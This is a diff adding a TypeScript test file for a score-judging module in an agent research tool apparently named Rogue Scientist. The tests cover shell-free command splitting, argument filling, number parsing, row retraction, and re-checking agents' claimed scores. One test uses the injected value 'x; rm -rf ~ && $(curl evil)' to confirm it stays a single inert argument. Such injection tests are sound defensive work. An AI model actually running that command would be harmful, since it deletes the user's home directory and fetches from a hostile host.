@@ -1,0 +1,204 @@
+/** The judge (src/board/judge.ts): the person's command, run by Rogue Scientist on the best row of the score file, and what is said of it. */
+import { afterEach, describe, expect, test } from "bun:test"
+import { appendFileSync, statSync, writeFileSync } from "node:fs"
+import { join } from "node:path"
+import { boot } from "../src/boot"
+import { JUDGE_OPENING, bestRow, disprovedIn, judgeArgv, judgeFor, judgeText, judged, judgedLine, numberIn, readJudges, readScoreFile, runJudge, scoreLines, sameScore, setJudge, splitCommand } from "../src/board/judge"
+import { FEED_LIMITS, Feed } from "../src/board/feed"
+import { rowHash } from "../src/board/row-identity"
+import { SCORE_FILE, scoreCount, scorePanel } from "../src/ui/kit/board"
+import { tempDir, until } from "./helpers"
+
+const NAMES = ["ROGUESCIENTIST_HOME", "ROGUESCIENTIST_PROVIDERS", "ROGUESCIENTIST_DISCOVERY", "ROGUESCIENTIST_SIM_SPEED", "ROGUESCIENTIST_BOARD_FEEDBACK"]
+const before = Object.fromEntries(NAMES.map(n => [n, process.env[n]]))
+const cores: Array<{ shutdown(): Promise<number> }> = []
+afterEach(async () => { for (const c of cores.splice(0)) await c.shutdown(); for (const n of NAMES) { if (before[n] === undefined) delete process.env[n]; else process.env[n] = before[n] } })
+const jsonl = (rows: object[]) => rows.map(r => JSON.stringify(r)).join("\n") + "\n"
+/** A judge that prints what a "model" file holds, as a judge would print a score. */
+const JUDGE = 'const t = await Bun.file(process.argv[2]!).text(); if (t.startsWith("fail")) { console.error("refused: " + t.trim()); process.exit(1) } console.log("fit_seconds: 3.1"); console.log(t.trim())\n'
+
+describe("the judge", () => {
+  test("a command is words, and nothing of a shell", () => {
+    expect(splitCommand("python3 judge.py {model}")).toEqual({ words: ["python3", "judge.py", "{model}"] })
+    expect(splitCommand(`  bun 'my judge.ts' "a b"  --best ""`)).toEqual({ words: ["bun", "my judge.ts", "a b", "--best", ""] })
+    for (const bad of ["a | b", "a && b", "a; b", "a > f", "echo `x`", "echo $(x)", "a $HOME", "a\\ b"]) expect(splitCommand(bad)).toMatchObject({ error: expect.stringContaining("run without a shell") })
+    expect(splitCommand("say 'unclosed")).toEqual({ error: "A quote in the command is not closed." }); expect(splitCommand("   ")).toEqual({ error: "There is no command." })
+  })
+  test("its blanks are filled from the best row, each as one word, whatever the row holds", () => {
+    expect(judgeArgv("python3 judge.py {model} --seed {seed}", { model: "models/a b.py", seed: 7 })).toEqual({ argv: ["python3", "judge.py", "models/a b.py", "--seed", "7"] })
+    // what an agent writes into a row stays one argument: there is no shell for it to be a command in
+    expect(judgeArgv("judge {model}", { model: "x; rm -rf ~ && $(curl evil)" })).toEqual({ argv: ["judge", "x; rm -rf ~ && $(curl evil)"] })
+    expect(judgeArgv("judge {model} {seed}", { score: 1, model: { a: 1 } })).toEqual({ error: `the best row of ${SCORE_FILE} has nothing in "model", "seed", which the judge's command needs` })
+  })
+  test("the number a judge printed, and whether it is the row's", () => {
+    expect(numberIn("fit_seconds: 3.43\nvalidation_characters: 248418\nval_bpc: 2.347622\n")).toEqual({ value: 2.347622, text: "2.347622" })
+    expect(numberIn("score 1.5e-3 done\n\n")).toEqual({ value: 0.0015, text: "1.5e-3" }); expect(numberIn("side=-7.25 ok")).toEqual({ value: -7.25, text: "-7.25" }); expect(numberIn("nothing here\n")).toBeUndefined(); expect(numberIn("fit_seconds: 3.1\ndone\n")).toBeUndefined()
+    // the same to as many decimals as the judge wrote
+    expect(sameScore({ value: 2.347622, text: "2.347622" }, 2.347622)).toBe(true); expect(sameScore({ value: 22.150006, text: "22.150006" }, 22.150005504170053)).toBe(true)
+    expect(sameScore({ value: 22.150006, text: "22.150006" }, 22.1500049)).toBe(false); expect(sameScore({ value: 2.35, text: "2.35" }, 2.347622)).toBe(true); expect(sameScore({ value: 2.36, text: "2.36" }, 2.347622)).toBe(false)
+    expect(sameScore({ value: 3, text: "3" }, 3.4)).toBe(true); expect(sameScore({ value: 3, text: "3" }, 3.6)).toBe(false)
+    // a judge that measured a model that diverged prints nan: a number, and never the row's
+    expect(numberIn("val_bpc: nan\n")).toEqual({ value: NaN, text: "nan" }); expect(numberIn("loss -inf")).toEqual({ value: -Infinity, text: "-inf" }); expect(numberIn("score: Infinity")).toEqual({ value: Infinity, text: "Infinity" })
+    expect(numberIn("info: done\n")).toBeUndefined(); expect(numberIn("nanoseconds 12")).toEqual({ value: 12, text: "12" }); expect(sameScore({ value: NaN, text: "nan" }, 2.3)).toBe(false)
+  })
+  test("the best row is the first with the best score", () => {
+    process.env.ROGUESCIENTIST_HOME = tempDir("roguescientist-judge-home-") // the rows a judge disproved are read from it: never the person's
+    const dir = tempDir("roguescientist-judge-")
+    expect(bestRow(dir)).toBeUndefined()
+    writeFileSync(join(dir, SCORE_FILE), jsonl([{ score: 3, goal: "min", model: "a" }, { note: "no score" }, { score: 2, model: "b" }, { score: 2, model: "c" }]) + "{bro")
+    // a row with a note and no score is an attempt that ended without one: it is counted as tried, and is never the best
+    expect(bestRow(dir)).toEqual({ best: { n: 3, score: 2, row: { score: 2, model: "b" } }, goal: "min", tried: 4 })
+    // a row taken back no longer counts, and the best of the rest is the best; NaN as Python writes it is an attempt that failed
+    writeFileSync(join(dir, SCORE_FILE), jsonl([{ score: 2.2, goal: "min", note: "lr 0.1" }, { score: 1.5, note: "copied the wrong number" }, { score: 2.18, note: "correction of row 2" }]))
+    expect(bestRow(dir)!.best).toMatchObject({ n: 2, score: 1.5 })
+    writeFileSync(join(dir, SCORE_FILE), jsonl([{ retracts: 2, note: "copied the wrong number" }]) + '{"score": NaN, "note": "lr 3"}\n', { flag: "a" })
+    expect(bestRow(dir)).toMatchObject({ best: { n: 3, score: 2.18 }, tried: 4 }); expect(readScoreFile(dir)).toMatchObject({ failed: 1, taken: new Set([2]) })
+  })
+  test("a score file is read once and then only where it grew, also one of many megabytes", () => {
+    const dir = tempDir("roguescientist-score-read-"), file = join(dir, SCORE_FILE)
+    expect(readScoreFile(dir)).toBeUndefined(); expect(scoreLines(dir)).toBeNull()
+    writeFileSync(file, jsonl([{ score: 3, goal: "min", note: "a" }, { note: "tried and gave none" }, { score: 2.5, note: "b" }]))
+    const one = readScoreFile(dir)!
+    expect(one).toMatchObject({ tried: 3, unscored: 1, best: { n: 3, score: 2.5 } }); expect(scoreLines(dir)).toBe(3)
+    // nothing written: the same reading, not a new one of the whole file
+    expect(readScoreFile(dir)).toBe(one)
+    // a row added: the rows before keep their numbers, and the reading handed out before is as it was
+    appendFileSync(file, jsonl([{ score: 2.1, note: "c" }]))
+    const two = readScoreFile(dir)!
+    expect(two).toMatchObject({ tried: 4, best: { n: 4, score: 2.1 } }); expect(two).not.toBe(one); expect(one.tried).toBe(3)
+    // a line still being written is a row of the file and is not read; whole, it is
+    appendFileSync(file, '{"score": 1.9, "no')
+    expect(readScoreFile(dir)).toMatchObject({ tried: 4, best: { n: 4 } }); expect(scoreLines(dir)).toBe(5)
+    appendFileSync(file, 'te": "d"}')
+    expect(readScoreFile(dir)).toMatchObject({ tried: 5, best: { n: 5, score: 1.9 } })
+    appendFileSync(file, "\n" + jsonl([{ retracts: 5, note: "wrong file" }]))
+    expect(readScoreFile(dir)).toMatchObject({ tried: 5, best: { n: 4, score: 2.1 }, taken: new Set([5]) }); expect(scoreLines(dir)).toBe(6)
+    // written anew, shorter or longer: read anew, and nothing of the file before is left
+    writeFileSync(file, jsonl([{ score: 9, goal: "max", note: "new work" }]))
+    expect(readScoreFile(dir)).toMatchObject({ tried: 1, goal: "max", best: { n: 1, score: 9 } })
+    writeFileSync(file, jsonl(Array.from({ length: 40 }, (_, i) => ({ score: 100 - i, goal: "min", note: `other work ${i}` }))))
+    expect(readScoreFile(dir)).toMatchObject({ tried: 40, goal: "min", best: { n: 40, score: 61 } })
+    // A file of 34 MB and 72,000 rows, as a live run of 19 hours left it (2026-12-09). Past 32 MB nothing of it was
+    // read: what keeps a goal saw no score, and roguescientist lines said "0 attempts by paths".
+    const big = tempDir("roguescientist-score-big-"), note = "x".repeat(460)
+    const lines: string[] = []
+    for (let i = 0; i < 72_000; i++) lines.push(JSON.stringify(i % 350 ? { path: `p${i % 86}`, note } : { path: `p${i % 86}`, score: 28 - i / 12_000, goal: "min", note }))
+    writeFileSync(join(big, SCORE_FILE), lines.join("\n") + "\n")
+    expect(statSync(join(big, SCORE_FILE)).size).toBeGreaterThan(32 * 1024 * 1024)
+    const read = readScoreFile(big)!
+    expect(read).toMatchObject({ tried: 72_000, unscored: 72_000 - 206, best: { n: 71_751 } }); expect(scoreLines(big)).toBe(72_000)
+    appendFileSync(join(big, SCORE_FILE), jsonl([{ path: "p1", score: 21, note: "one more" }]))
+    expect(readScoreFile(big)).toMatchObject({ tried: 72_001, best: { n: 72_001, score: 21 } })
+    // larger than is read at all: said as not read, never as an empty file
+    const saved = FEED_LIMITS.score
+    try { FEED_LIMITS.score = 1000; expect(readScoreFile(big)).toBeUndefined(); expect(scoreLines(big)).toBeUndefined() } finally { FEED_LIMITS.score = saved }
+    expect(readScoreFile(big)).toMatchObject({ tried: 72_001 })
+  })
+  test("set for a directory, it runs on the best row and says whether the row's number is the judge's", async () => {
+    process.env.ROGUESCIENTIST_HOME = tempDir("roguescientist-judge-home-")
+    const dir = tempDir("roguescientist-judge-work-")
+    expect(judgeFor(dir)).toBeUndefined(); expect(await runJudge(dir)).toBeUndefined()
+    expect(setJudge(dir, "bun judge.ts | tee log")).toContain("run without a shell"); expect(readJudges()).toEqual({})
+    expect(setJudge(dir, ` ${process.execPath} judge.ts {model} `, 5)).toBeUndefined(); expect(judgeFor(dir)).toEqual({ command: `${process.execPath} judge.ts {model}`, setAt: 5 })
+    expect(await runJudge(dir)).toBeUndefined() // no score file yet
+    writeFileSync(join(dir, "judge.ts"), JUDGE); writeFileSync(join(dir, "good.txt"), "val_bpc: 2.347622\n"); writeFileSync(join(dir, "off.txt"), "val_bpc: 2.41\n"); writeFileSync(join(dir, "broken.txt"), "fail: fit took 31 s\n"); writeFileSync(join(dir, "mute.txt"), "done\n")
+    const rows = (model: unknown, score = 2.347622) => writeFileSync(join(dir, SCORE_FILE), jsonl([{ score: 3.66, goal: "min", model: "base.txt" }, { score, model }]))
+    rows("good.txt")
+    const ok = (await runJudge(dir))!
+    expect(ok).toMatchObject({ n: 2, claimed: 2.347622, value: 2.347622, text: "2.347622", same: true }); expect(judged.get(dir)).toBe(ok); expect(judgedLine(ok)).toMatch(/^judged by Rogue Scientist at \d\d:\d\d: 2\.347622, as row 2 says$/)
+    rows("off.txt")
+    const off = (await runJudge(dir))!
+    expect(off).toMatchObject({ value: 2.41, same: false }); expect(judgedLine(off)).toMatch(/: 2\.41, where row 2 says 2\.347622$/)
+    expect(judgeText(off).startsWith(`${JUDGE_OPENING} on the best row of ${SCORE_FILE} (row 2, score 2.347622): ${process.execPath} judge.ts {model}\nIt printed 2.41, and the row says 2.347622.`)).toBe(true); expect(judgeText(off)).toContain("val_bpc: 2.41")
+    // the agent is told the exact line that takes the row back, with its number: a corrected row beside it left it the best
+    expect(judgeText(off)).toContain(`take it back by appending this line to ${SCORE_FILE}, with what was wrong as its note: {"retracts": 2, "note": "why"}`); expect(judgeText(off)).not.toContain("appending a corrected row")
+    // the row the judge disproved no longer counts, for the judge as for the board: the best row after it is the one judged next
+    expect(disprovedIn(dir)).toEqual([{ n: 2, score: 2.347622, judged: "2.41", hash: rowHash({ score: 2.347622, model: "off.txt" }) }]); expect(bestRow(dir)!.best).toMatchObject({ n: 1, score: 3.66 })
+    rows("good.txt")
+    expect(bestRow(dir)!.best).toMatchObject({ n: 2, score: 2.347622, row: { model: "good.txt" } })
+    expect(await runJudge(dir)).toMatchObject({ same: true, n: 2 })
+    rows("broken.txt", 2.3)
+    const broken = (await runJudge(dir))!
+    expect(broken).toMatchObject({ failed: "it ended with status 1" }); expect(broken.tail).toContain("refused: fail: fit took 31 s"); expect(judgedLine(broken)).toMatch(/^not judged at \d\d:\d\d: it ended with status 1$/); expect(judgeText(broken)).toContain("There is no verdict: it ended with status 1.")
+    rows("mute.txt", 2.3); expect(await runJudge(dir)).toMatchObject({ failed: "its last line holds no number" })
+    rows(undefined, 2.3); expect(await runJudge(dir)).toMatchObject({ failed: expect.stringContaining('has nothing in "model"') })
+    // another command judges afresh: what the last one disproved counts again
+    expect(setJudge(dir, "no-such-program-here {model}")).toBeUndefined(); expect(disprovedIn(dir)).toEqual([]); rows("good.txt"); expect(await runJudge(dir)).toMatchObject({ failed: expect.stringContaining("it could not be run") })
+    // a judge that runs too long is stopped
+    writeFileSync(join(dir, "slow.ts"), "await new Promise(r => setTimeout(r, 20000))\n"); setJudge(dir, `${process.execPath} slow.ts`)
+    expect(await runJudge(dir, 300)).toMatchObject({ failed: "it was stopped after 0 minutes" })
+    expect(setJudge(dir, "")).toBeUndefined(); expect(judgeFor(dir)).toBeUndefined()
+  }, 30_000)
+  test("the board matches verdicts against the complete row before projecting its columns", async () => {
+    process.env.ROGUESCIENTIST_HOME = tempDir("roguescientist-judge-home-")
+    const dir = tempDir("roguescientist-judge-work-"), file = join(dir, SCORE_FILE)
+    const row = { score: 2, goal: "min", model: "a.txt", note: "x".repeat(500), params: { layers: [4, 8] } }
+    writeFileSync(file, jsonl([row, { score: 3 }]))
+    writeFileSync(join(dir, "judge.ts"), JUDGE)
+    writeFileSync(join(dir, "a.txt"), "4\n")
+    setJudge(dir, `${process.execPath} judge.ts {model}`)
+    expect(await runJudge(dir)).toMatchObject({ same: false, n: 1, hash: rowHash(row) })
+    const feed = new Feed(dir)
+    await feed.refresh([SCORE_FILE])
+    const data = { ...feed.data(SCORE_FILE), disproved: disprovedIn(dir) }
+    expect(scoreCount(scorePanel(data)!, data).best).toMatchObject({ n: 2, score: 3 })
+    writeFileSync(file, jsonl([{ ...row, params: { layers: [8, 4] } }, { score: 3 }]))
+    const replacement = new Feed(dir)
+    await replacement.refresh([SCORE_FILE])
+    const revised = { ...replacement.data(SCORE_FILE), disproved: data.disproved }
+    expect(scoreCount(scorePanel(revised)!, revised).best).toMatchObject({ n: 1, score: 2 })
+  })
+  test("a verdict is kept with the Rogue Scientist home: it is there when Rogue Scientist is opened again, says its day when that is not today, and goes with the judge it was of", async () => {
+    const home = tempDir("roguescientist-judge-home-"), dir = tempDir("roguescientist-judge-work-")
+    process.env.ROGUESCIENTIST_HOME = home
+    setJudge(dir, `${process.execPath} judge.ts {model}`)
+    writeFileSync(join(dir, "judge.ts"), JUDGE); writeFileSync(join(dir, "good.txt"), "0.834404\n"); writeFileSync(join(dir, SCORE_FILE), jsonl([{ score: 0.834404, goal: "max", model: "good.txt" }]))
+    const ok = (await runJudge(dir))!
+    expect(ok.same).toBe(true)
+    // another home knows nothing of it; this home, read anew as a new Rogue Scientist would, still does
+    process.env.ROGUESCIENTIST_HOME = tempDir("roguescientist-judge-home-"); expect(judged.get(dir)).toBeUndefined()
+    process.env.ROGUESCIENTIST_HOME = home; expect(judged.get(dir)).toEqual(ok)
+    // the day after, the line says which day the judge ran
+    const day = new Date(ok.at - 30 * 3_600_000)
+    expect(judgedLine({ ...ok, at: day.getTime() })).toMatch(new RegExp(`^judged by Rogue Scientist at \\d\\d:\\d\\d on ${day.getDate()} [A-Z][a-z]{2}: 0\\.834404, as row 1 says$`))
+    // another judge judges afresh: the verdict of the one before is not shown as its own
+    setJudge(dir, `${process.execPath} judge.ts {model} --strict`); expect(judged.get(dir)).toBeUndefined()
+  })
+  test("after a turn, a new best row is judged by itself where the agent is allowed everything, and the agent is told when the judge disagrees", async () => {
+    Object.assign(process.env, { ROGUESCIENTIST_HOME: tempDir("roguescientist-judge-home-"), ROGUESCIENTIST_PROVIDERS: "sim", ROGUESCIENTIST_DISCOVERY: "off", ROGUESCIENTIST_SIM_SPEED: "400", ROGUESCIENTIST_BOARD_FEEDBACK: "off" })
+    const cwd = tempDir("roguescientist-judge-work-")
+    writeFileSync(join(cwd, "judge.ts"), JUDGE); writeFileSync(join(cwd, "m.txt"), "val: 2.5\n")
+    setJudge(cwd, `${process.execPath} judge.ts {model}`)
+    const core = boot({ cwd, ui: true }); cores.push(core)
+    core.workspace.bounds = { x: 0, y: 0, w: 200, h: 50 }
+    const lab = core.lab
+    const asking = lab.createSession({ target: { provider: "sim" }, cwd, permissionMode: "ask" }), free = lab.createSession({ target: { provider: "sim" }, cwd, permissionMode: "allow-all" })
+    const notices = (id: string) => lab.session(id)!.items.flatMap(i => (i.kind === "notice" ? [i.text] : []))
+    const told = (id: string) => lab.session(id)!.items.filter(i => i.kind === "user" && i.text.startsWith(JUDGE_OPENING))
+    writeFileSync(join(cwd, SCORE_FILE), jsonl([{ score: 2.5, goal: "min", model: "m.txt" }]))
+    // where the agent has to ask, the judge does not run by itself
+    await lab.send(asking.record.id, "hello"); await until(() => lab.session(asking.record.id)!.record.status === "idle", 4000); await new Promise(r => setTimeout(r, 400)); expect(judged.get(cwd)).toBeUndefined()
+    await lab.send(free.record.id, "hello")
+    await until(() => notices(free.record.id).some(n => n.startsWith("The judge: judged by Rogue Scientist")), 8000)
+    expect(notices(free.record.id).at(-1)).toMatch(/^The judge: judged by Rogue Scientist at \d\d:\d\d: 2\.5, as row 1 says\.$/); expect(told(free.record.id)).toHaveLength(0)
+    // the same best row is not judged twice
+    const at = judged.get(cwd)!.at
+    await lab.send(free.record.id, "hello again"); await until(() => lab.session(free.record.id)!.record.status === "idle", 4000); await new Promise(r => setTimeout(r, 400)); expect(judged.get(cwd)!.at).toBe(at)
+    // a better row that the judge does not confirm is said to the agent
+    writeFileSync(join(cwd, SCORE_FILE), jsonl([{ score: 2.5, goal: "min", model: "m.txt" }, { score: 2.1, model: "m.txt" }]))
+    await lab.send(free.record.id, "hello once more")
+    await until(() => told(free.record.id).length === 1, 8000)
+    expect(told(free.record.id)[0]).toMatchObject({ source: "collab", from: "Rogue Scientist" }); expect(notices(free.record.id).some(n => /The judge: judged by Rogue Scientist at \d\d:\d\d: 2\.5, where row 2 says 2\.1\./.test(n))).toBe(true)
+    // the disproved row no longer counts: when the agent's answer has ended, the best row after it is judged, and holds
+    const confirmed = () => notices(free.record.id).filter(n => /The judge: judged by Rogue Scientist at \d\d:\d\d: 2\.5, as row 1 says\.$/.test(n)).length
+    await until(() => confirmed() === 2, 8000)
+    expect(judged.get(cwd)).toMatchObject({ n: 1, same: true }); expect(told(free.record.id)).toHaveLength(1)
+    await until(() => lab.session(free.record.id)!.record.status === "idle", 8000)
+    // A different input with the same claimed score at the same position must be judged afresh.
+    writeFileSync(join(cwd, "replacement.txt"), "val: 2.6\n")
+    writeFileSync(join(cwd, SCORE_FILE), jsonl([{ score: 2.5, goal: "min", model: "replacement.txt" }]))
+    await lab.send(free.record.id, "judge the replacement")
+    await until(() => judged.get(cwd)?.value === 2.6, 8000)
+    expect(judged.get(cwd)).toMatchObject({ n: 1, same: false })
+  }, 40_000)
+})
